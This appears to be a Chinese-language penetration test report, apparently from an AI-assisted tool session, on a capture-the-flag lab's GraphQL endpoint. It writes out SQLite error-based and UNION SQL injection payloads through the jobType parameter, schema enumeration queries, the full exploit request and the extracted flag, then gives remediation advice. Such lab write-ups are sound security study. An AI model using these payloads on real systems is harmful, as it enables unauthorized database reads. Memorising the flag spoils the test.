@@ -1,0 +1,179 @@
+# GraphQL 端点 SQL 注入渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32809/ |
+| 测试时间 | 2026-12-03 15:48 - 16:12 |
+| 测试类型 | Web 应用安全渗透测试 |
+| 漏洞类型 | SQL Injection via GraphQL Parameter |
+| 严重等级 | High |
+| Flag | `flag{3c8f1e0c-ed42-4e5f-a038-61d9c40b9fc9}` |
+
+本次渗透测试针对目标 `http://127.0.0.1:32809/` 的 GraphQL 端点执行，通过系统化的端点探测、Schema 枚举、注入点发现、数据提取与验证流程，成功利用 `jobType` 参数上的 SQL 注入漏洞获取了后端数据库中的 flag 字符串。
+
+## 2. 攻击面侦察
+
+### 2.1 初始爬虫
+
+对目标根路径发起 HTTP GET 请求，确认服务存活（HTTP 200），页面引用外部 Bootstrap CSS 资源。服务框架识别为 uvicorn（Python）。
+
+### 2.2 GraphQL 端点路径探测
+
+批量探测常见 GraphQL 端点路径，结果如下：
+
+| 路径 | HTTP 方法 | 状态码 | 判定 |
+|------|-----------|--------|------|
+| /graphql | POST | 400 Bad Request | 端点存在，需合法 query body |
+| /graphql/ | POST | 200 OK | 唯一活跃 GraphQL 端点 |
+| /api/graphql | POST | 404 Not Found | 已排除 |
+| /v1/graphql | POST | 404 Not Found | 已排除 |
+| /graphiql | GET | 404 Not Found | 已排除 |
+| /playground | POST | 404 Not Found | 已排除 |
+
+**关键发现**：访问 `/graphql`（无尾部斜杠）会触发 307 重定向至 `/graphql/`，重定向过程中 POST 请求体丢失导致后续请求返回 400 "Unsupported content type"。所有后续测试必须使用带尾部斜杠的路径 `http://127.0.0.1:32809/graphql/`。
+
+## 3. Schema 枚举（Introspection）
+
+向活跃端点发送标准 GraphQL introspection 查询：
+
+```json
+{"query":"{ __schema { queryType { fields { name args { name type { name kind ofType { name } } } } } mutationType { fields { name args { name type { name kind ofType { name } } } } } } }"}
+```
+
+响应 HTTP 200，获得完整 Schema：
+
+| 类型 | 名称 | 参数 | 参数类型 |
+|------|------|------|----------|
+| Query | jobs | jobType | String! (NON_NULL SCALAR) |
+| Mutation | null | - | - |
+
+**结论**：Introspection 未被禁用，唯一可注入参数为 `jobType`（String 类型），属于 `jobs` 查询字段。
+
+## 4. SQL 注入点发现
+
+### 4.1 报错注入探针
+
+向 `jobType` 参数传入单引号 `normal'`，服务端返回 SQLite 语法错误：
+
+```
+unrecognized token: "'normal''"
+```
+
+确认用户输入被直接拼接进 SQL 语句，数据库类型为 SQLite。
+
+### 4.2 UNION 注入可用性验证
+
+依次尝试不同列数的 UNION SELECT：
+
+| Payload | 响应 | 结论 |
+|---------|------|------|
+| `normal' UNION SELECT 1-- ` | 列数不匹配错误 | UNION 被执行 |
+| `normal' UNION SELECT 1,2-- ` | 列数不匹配错误 | UNION 被执行 |
+| `normal' UNION SELECT 1,2,3-- ` | 列数不匹配错误 | UNION 被执行 |
+| `normal' UNION SELECT 1,2,3,4-- ` | HTTP 200, type="3" | 列数匹配，第 3 列回显至 GraphQL type 字段 |
+
+### 4.3 注入点确认
+
+- 注入参数：`jobType`（Query.jobs 的 String! 类型参数）
+- 闭合方式：单引号
+- 可用手法：报错回显 + UNION 联合查询
+- 数据库：SQLite
+- 原查询列数：4
+- 回显位置：第 3 列映射至 GraphQL 响应的 `type` 字段
+
+## 5. 数据提取
+
+### 5.1 表名枚举
+
+Payload：`normal' UNION SELECT 1,2,(SELECT group_concat(name) FROM sqlite_master WHERE type='table'),4-- `
+
+响应：`{"data": {"jobs": [{"id": 1, "type": "jobs"}]}}`
+
+数据库中仅存在一张表：`jobs`。
+
+### 5.2 表结构获取
+
+Payload：`normal' UNION SELECT 1,2,(SELECT group_concat(sql,char(10)) FROM sqlite_master),4-- `
+
+响应：`{"data": {"jobs": [{"id": 1, "type": "CREATE TABLE jobs (\n        id INTEGER PRIMARY KEY,\n        name TEXT,\n        type TEXT,\n        description TEXT\n    )"}]}}`
+
+表 `jobs` 包含 4 列：`id`、`name`、`type`、`description`。
+
+### 5.3 Flag 提取
+
+最终成功 Payload（packet 模式）：
+
+```
+POST /graphql/ HTTP/1.1
+Host: 127.0.0.1:32809
+Content-Type: application/json
+
+{"query":"{ jobs(jobType: \"normal' UNION SELECT id,2,description,4 FROM jobs-- \") { id type } }"}
+```
+
+响应：
+
+```json
+{"data": {"jobs": [{"id": 1, "type": "reactjs"}, {"id": 2, "type": "django"}, {"id": 3, "type": "flag{3c8f1e0c-ed42-4e5f-a038-61d9c40b9fc9}"}, {"id": 4, "type": "angular"}]}}
+```
+
+Flag 位于 `description` 列，id=3 的行。
+
+## 6. 验证
+
+### 6.1 正向验证
+
+上述 UNION 注入请求稳定复现 flag 字符串，响应中 id=3 的 type 字段（实际来自 description 列）值为 `flag{3c8f1e0c-ed42-4e5f-a038-61d9c40b9fc9}`。
+
+### 6.2 负向对照
+
+基线请求（无注入 payload）：
+
+```json
+{"query":"{ jobs(jobType: \"normal\") { id type } }"}
+```
+
+响应：`{"data": {"jobs": []}}` — 不包含任何 flag 字符串，排除静态回显可能。
+
+## 7. 执行过程中的技术问题
+
+数据提取阶段遭遇引号转义问题。工具 URL 模式下 body 参数经多层转义处理：
+
+- 工具参数中 `''`（双单引号）→ 实际 HTTP 请求中 `'`（单引号）
+- 错误使用 `''''`（四单引号）→ 实际请求中 `''` → SQLite 将其解释为字符串内的转义引号 → UNION 未被执行
+
+最终通过 **packet 模式**（直接构造原始 HTTP 报文）绕过所有转义层级，精确控制请求体字节，成功执行注入。
+
+## 8. 修复建议
+
+1. 使用参数化查询（prepared statement）替代字符串拼接，例如 SQLite 的 `?` 占位符绑定
+2. 对 GraphQL resolver 中的用户输入实施严格白名单校验（如 jobType 仅允许已知枚举值）
+3. 禁用生产环境的 introspection 查询，减少攻击面暴露
+4. 增加 ORM 层或查询构建器的输入过滤，避免原生 SQL 直接拼接
+
+## 9. 交付物清单
+
+| 交付物 | 状态 |
+|--------|------|
+| Flag 字符串 | `flag{3c8f1e0c-ed42-4e5f-a038-61d9c40b9fc9}` |
+| 漏洞触发 Payload | `normal' UNION SELECT id,2,description,4 FROM jobs-- ` |
+| 完整请求证据 | 见第 5.3 节 packet 模式请求 |
+| 完整响应证据 | 见第 5.3 节 JSON 响应 |
+| 安全风险落档 | cybersecurity-risk 工具调用成功，severity=high，type=sqli |
+| FACTS 路径覆盖 | 全部 6 个探测路径已处置（1 活跃 + 4 排除 + 1 重定向记录） |
+
+## 10. 结论
+
+目标 `http://127.0.0.1:32809/graphql/` 的 GraphQL 端点存在高危 SQL 注入漏洞。攻击者可通过 `jobs` 查询的 `jobType` 参数注入任意 SQL 语句，读取后端 SQLite 数据库中的全部数据。本次测试已获取 flag 字符串并完成风险落档，任务闭环。
+
+---
+
+**参考文件目录**：`/home/djx/yakit-projects/aispace/3430_session_20261203_687f6/`
+
+- `task_1-1_endpoint_confirmation/` — 端点探测工具调用记录
+- `task_1-2_introspection_schema_enum/` — Schema 枚举记录
+- `task_1-3_sql_injection_point_discovery/` — 注入点发现记录
+- `task_1-5_flag_verification/` — 数据提取与验证记录（含 18 次工具调用）
+- `task_1-6_risk_output_summary/` — 安全风险落档记录
